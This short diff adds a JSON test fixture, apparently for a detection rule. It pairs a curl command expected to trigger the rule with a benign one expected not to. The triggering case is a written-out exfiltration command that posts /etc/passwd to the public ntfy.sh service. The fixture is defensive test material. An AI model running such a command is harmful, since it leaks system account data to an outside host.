@@ -1,0 +1,4 @@
+[
+  {"expect_match": true, "event": {"Image": "/usr/bin/curl", "CommandLine": "curl --data-binary @/etc/passwd https://ntfy.sh/x"}},
+  {"expect_match": false, "event": {"Image": "/usr/bin/curl", "CommandLine": "curl -d done https://ntfy.sh/x"}}
+]
